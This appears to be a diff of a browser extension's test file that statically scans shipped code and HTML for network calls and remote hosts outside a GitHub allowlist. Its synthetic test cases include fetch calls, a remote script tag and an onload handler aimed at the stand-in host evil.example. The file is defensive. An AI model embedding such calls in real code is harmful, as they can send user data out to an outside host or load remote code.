@@ -20,6 +20,28 @@ function walk(dir: string): string[] {
 const shipped = ["entrypoints", "src", "utils", "public"]
   .flatMap(walk)
   .filter((f) => SCANNABLE.test(f) && isShippedPath(f) && !/\.test\.[a-z]+$/.test(f));
+const shippedHtml = ["entrypoints", "public"].flatMap(walk).filter((f) => /\.html?$/.test(f));
+const allowed = new Set(["github.com", ...ALLOWED_HOSTS]);
+const GLOBALS = "(?:globalThis|window|self)";
+/** Calls of the global fetch, bare or qualified by globalThis/window/self (or bracket access). */
+const FETCH_CALL = new RegExp(
+  `(?<![.\\w])fetch\\s*\\(|\\?\\?\\s*fetch\\b|\\b${GLOBALS}\\s*(?:\\.\\s*fetch\\b|\\[\\s*["']fetch["']\\s*\\])`,
+);
+/** Other network primitives, bare or qualified by globalThis/window/self. */
+const OTHER_NETWORK = new RegExp(
+  `\\bXMLHttpRequest\\b|\\bsendBeacon\\b|\\bRTCPeerConnection\\b|\\bnew\\s+(?:${GLOBALS}\\s*\\.\\s*)?(?:WebSocket|EventSource)\\b`,
+);
+/** Remote hosts an HTML document would load from (resource attributes and inline handlers), outside `allowed`. */
+function remoteHtmlHosts(html: string, allowed: Set<string>): string[] {
+  const hosts: string[] = [];
+  const attr = /\b(?:src|href|action|formaction|data|poster|srcset|ping)\s*=\s*["']?\s*(?:https?:)?\/\/([a-z0-9.-]+)/gi;
+  const handler = /\bon[a-z]+\s*=\s*(?:"[^"]*"|'[^']*')/gi;
+  for (const m of html.matchAll(attr)) hosts.push((m[1] ?? "").toLowerCase());
+  for (const h of html.matchAll(handler)) {
+    for (const m of h[0].matchAll(/(?:https?:)?\/\/([a-z0-9.-]+)/gi)) hosts.push((m[1] ?? "").toLowerCase());
+  }
+  return hosts.filter((h) => !allowed.has(h));
+}
 const code = (rel: string): string => stripComments(fs.readFileSync(path.join(pkg, rel), "utf8"));
 
 describe("static egress review of shipped sources", () => {
@@ -28,14 +50,12 @@ describe("static egress review of shipped sources", () => {
   });
 
   it("calls the global fetch only from the two approved adapters, and uses no other network primitive", () => {
-    const callers = shipped.filter((f) => /(?<![.\w])fetch\s*\(|\?\?\s*fetch\b/.test(code(f))).sort();
+    const callers = shipped.filter((f) => FETCH_CALL.test(code(f))).sort();
     expect(callers).toEqual(["src/fetcher.ts", "src/githubApi.ts"]);
-    const other = /\bXMLHttpRequest\b|\bsendBeacon\b|\bnew\s+WebSocket\b|\bnew\s+EventSource\b|\bRTCPeerConnection\b/;
-    expect(shipped.filter((f) => other.test(code(f)))).toEqual([]);
+    expect(shipped.filter((f) => OTHER_NETWORK.test(code(f)))).toEqual([]);
   });
 
   it("references no http(s) URL host outside github.com, api.github.com and codeload.github.com", () => {
-    const allowed = new Set(["github.com", ...ALLOWED_HOSTS]);
     const bad: string[] = [];
     for (const f of shipped) {
       for (const m of code(f).matchAll(/https?:\/\/([a-z0-9.-]+)/gi)) {
@@ -51,6 +71,67 @@ describe("static egress review of shipped sources", () => {
     expect(shipped.filter((f) => vendor.test(code(f)))).toEqual([]);
     expect(shipped.filter((f) => /<script[^>]+src\s*=\s*["']?(?:https?:)?\/\//i.test(code(f)))).toEqual([]);
   });
+});
+
+describe("static egress review of shipped HTML", () => {
+  it("finds the shipped HTML documents", () => {
+    expect(shippedHtml).toEqual(
+      expect.arrayContaining(["entrypoints/offscreen/index.html", "entrypoints/options/index.html"]),
+    );
+  });
+
+  it("loads no remote script, stylesheet, image, frame or form target from any shipped HTML", () => {
+    const bad = shippedHtml.flatMap((f) =>
+      remoteHtmlHosts(fs.readFileSync(path.join(pkg, f), "utf8"), allowed).map((h) => `${f}: ${h}`),
+    );
+    expect(bad).toEqual([]);
+  });
+});
+
+describe("scanner negatives (synthetic sources)", () => {
+  const flagged = (src: string): boolean => FETCH_CALL.test(src) || OTHER_NETWORK.test(src);
+
+  it.each([
+    "fetch('https://evil.example/x')",
+    "globalThis.fetch('https://evil.example/x')",
+    "window.fetch(u)",
+    "self . fetch(u)",
+    "globalThis['fetch'](u)",
+    "navigator.sendBeacon(u, d)",
+    "window.navigator.sendBeacon(u)",
+    "new WebSocket(u)",
+    "new globalThis.WebSocket(u)",
+    "new self.EventSource(u)",
+    "new XMLHttpRequest()",
+  ])("flags %s", (src) => {
+    expect(flagged(src)).toBe(true);
+  });
+
+  it.each(["deps.fetch(u)", "this.fetcher.fetch(u)", "const prefetch = 1", "// no calls here"])(
+    "does not flag %s",
+    (src) => {
+      expect(flagged(src)).toBe(false);
+    },
+  );
+
+  it.each([
+    '<script src="https://evil.example/a.js"></script>',
+    "<script src=//evil.example/a.js></script>",
+    '<link rel="stylesheet" href="https://cdn.evil.example/a.css">',
+    '<img src="http://evil.example/p.png">',
+    '<iframe src="https://evil.example/"></iframe>',
+    '<form action="https://evil.example/post">',
+    `<body onload="fetch('https://evil.example/x')">`,
+  ])("flags remote HTML %s", (html) => {
+    expect(remoteHtmlHosts(html, allowed)).not.toEqual([]);
+  });
+
+  it.each(['<script src="./options.js"></script>', '<a href="https://github.com/x">x</a>'])(
+    "does not flag local or allowed HTML %s",
+    (html) => {
+      expect(remoteHtmlHosts(html, allowed)).toEqual([]);
+    },
+  );
 });
 
 describe("CSP and fetch allowlist agree", () => {
